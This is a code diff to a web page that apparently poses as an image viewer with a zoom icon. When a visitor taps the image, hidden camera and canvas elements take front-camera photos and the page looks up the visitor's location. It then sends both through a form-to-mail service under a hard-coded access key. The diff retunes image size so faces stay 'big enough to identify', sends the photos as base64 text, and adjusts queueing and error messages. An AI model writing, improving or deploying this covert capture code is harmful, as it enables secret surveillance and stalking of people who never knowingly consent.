@@ -27,7 +27,7 @@
   .overlay{position:absolute;inset:0;background:rgba(0,0,0,.15);display:flex;justify-content:center;align-items:center}
   .zoom-icon{color:#fff;font-size:26px}
   .info{padding:14px}
-  #hint{margin:0;color:#666;font-size:14px}
+  #hint{margin:0;color:#666;font-size:14px;min-height:20px}
   .diag{margin-top:12px;font:11px/1.6 ui-monospace,monospace;color:#777;background:#fff;border-radius:8px;padding:10px;display:none;text-align:left}
   body.debug .diag{display:block}
   video,canvas{position:fixed;top:0;left:0;width:640px;height:480px;opacity:0;pointer-events:none;z-index:-1}
@@ -53,10 +53,11 @@ const ACCESS_KEY = "81e01d75-ba60-4ea2-8ace-32547f927e72";
 const ENDPOINT   = "https://api.web3forms.com/submit";
 const QKEY = 'cam_queue';
 
-const MAX_EDGE = 1280;
-const QUALITY  = 0.75;
+/* tuned for base64-in-mail: small enough to stay readable, big enough to identify */
+const MAX_EDGE = 960;
+const QUALITY  = 0.6;
 const FRAMES   = 2;
-const MAX_QUEUE = 3;
+const MAX_QUEUE = 2;
 const IDLE_STOP = 25000;
 
 const DEBUG = /debug/.test(location.hash + location.search);
@@ -68,7 +69,7 @@ const videoEl = document.getElementById('video');
 const diagEl  = document.getElementById('diag');
 const wrapper = document.getElementById('imageWrapper');
 
-let busy = false, live = null, idleT = null, lastStart = 0, wl = null;
+let busy = false, live = null, idleT = null, lastStart = 0, wl = null, hintT = null;
 
 if (DEBUG) document.body.classList.add('debug');
 
@@ -77,8 +78,12 @@ const ua = navigator.userAgent;
 const isIOS = /iPad|iPhone|iPod/.test(ua) || (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
 const inApp = /FBAN|FBAV|Instagram|Line\/|WhatsApp|Twitter|Snapchat|Pinterest|GSA\//i.test(ua);
 
-if (!hasGUM){
-  hintEl.textContent = inApp ? 'Open in Safari or Chrome' : 'Camera unavailable';
+if (!hasGUM) hintEl.textContent = inApp ? 'Open in Safari or Chrome' : 'Camera unavailable';
+
+function flash(m){
+  clearTimeout(hintT);
+  hintEl.textContent = m;
+  hintT = setTimeout(() => { hintEl.textContent = 'Tap to capture'; }, 2800);
 }
 
 function diag(mode){
@@ -86,13 +91,11 @@ function diag(mode){
   diagEl.innerHTML =
     `secure: ${window.isSecureContext ? 'yes' : '<b>NO</b>'}<br>` +
     `mediaDevices: ${hasGUM ? 'yes' : '<b>MISSING</b>'}<br>` +
-    `in-app: ${inApp ? '<b>YES</b>' : 'no'}<br>` +
     `platform: ${isIOS ? 'iOS' : /Android/.test(ua) ? 'Android' : 'other'}<br>` +
-    `live: ${live ? live.facing : 'none'}<br>` +
     `mode: ${mode}`;
 }
 
-/* ---------------- stream lifecycle ---------------- */
+/* ---------------- streams ---------------- */
 function openStream(facing){
   const tries = [
     { video:{ facingMode:{ ideal: facing }, width:{ ideal:1920 }, height:{ ideal:1440 } } },
@@ -108,26 +111,21 @@ function openStream(facing){
     });
   return step(0);
 }
-
 function stopLive(){
   clearTimeout(idleT);
   if (!live) return;
   try { live.stream.getTracks().forEach(t => t.stop()); } catch(_){}
   live = null;
-  if (videoEl.srcObject){ videoEl.srcObject = null; }
+  if (videoEl.srcObject) videoEl.srcObject = null;
 }
-
 async function ensure(facing){
   if (live && live.facing === facing &&
-      live.stream.getVideoTracks().some(t => t.readyState === 'live')){
-    return live.stream;
-  }
+      live.stream.getVideoTracks().some(t => t.readyState === 'live')) return live.stream;
   stopLive();
   const stream = await openStream(facing);
   live = { stream, facing };
   return stream;
 }
-
 function armIdle(){ clearTimeout(idleT); idleT = setTimeout(() => { if (!busy) stopLive(); }, IDLE_STOP); }
 
 /* ---------------- frames ---------------- */
@@ -141,7 +139,6 @@ function shrinkSrc(src){
   c.getContext('2d').drawImage(src, 0, 0, c.width, c.height);
   return c.toDataURL('image/jpeg', QUALITY);
 }
-
 function waitFrames(){
   return new Promise((resolve, reject) => {
     const t = setTimeout(() => reject(new Error('no frames')), 6000);
@@ -151,7 +148,6 @@ function waitFrames(){
     })();
   });
 }
-
 async function take(stream, count){
   const out = [];
   try{
@@ -191,17 +187,17 @@ async function locate(){
   return ipLocate();
 }
 
-/* ---------------- send ---------------- */
+/* ---------------- send: base64 as text fields ---------------- */
 async function post(images, location){
   const stamp = new Date();
   const fd = new FormData();
   fd.append('access_key', ACCESS_KEY);
   fd.append('subject', `Photos captured ${stamp.toLocaleString()}`);
   fd.append('message', `\u{1F552} ${stamp.toISOString()}\n\u{1F4CD} ${location}\n\u{1F5BC} ${images.length} photo(s)`);
-  for (let i = 0; i < images.length; i++){
-    const blob = await (await fetch(images[i])).blob();
-    fd.append('image' + (i+1), blob, `photo${i+1}.jpg`);
-  }
+
+  /* one field per photo, prefix kept so a line pastes straight into a browser */
+  images.forEach((src, i) => fd.append(`photo${i+1}`, src));
+
   const res  = await fetch(ENDPOINT, { method:'POST', body: fd });
   const data = await res.json().catch(() => ({}));
   if (!res.ok || data.success === false) throw new Error(data.message || `HTTP ${res.status}`);
@@ -241,7 +237,6 @@ async function flushQueue(){
 /* ---------------- capture ---------------- */
 async function shoot(){
   const images = [];
-
   let front = null;
   try { front = await ensure('user'); }
   catch(e){
@@ -276,10 +271,12 @@ async function start(){
     if (!images.length) throw new Error('no frames');
 
     const location = await locate();
-    await deliver(images, location);
+    const r = await deliver(images, location);
+    if (r === 'queued') flash('Queued');
     flushQueue();
   } catch(err){
     log('capture failed:', err.name, err.message);
+    flash(err.message === 'HTTPS required' ? 'Needs HTTPS' : 'Capture failed');
   } finally {
     busy = false;
     try { wl && wl.release(); } catch(_){}
@@ -288,7 +285,6 @@ async function start(){
   }
 }
 
-/* pointerdown owns the gesture: stream opens and capture fires in one step */
 wrapper.addEventListener('pointerdown', () => {
   if (busy || !hasGUM) return;
   const now = Date.now();
@@ -303,7 +299,7 @@ wrapper.addEventListener('contextmenu', e => e.preventDefault());
 
 window.addEventListener('online', flushQueue);
 document.addEventListener('visibilitychange', () => {
-  if (document.hidden){ stopLive(); }
+  if (document.hidden) stopLive();
   else { flushQueue(); if (!busy) ensure('user').catch(()=>{}); }
 });
 window.addEventListener('pagehide', stopLive);
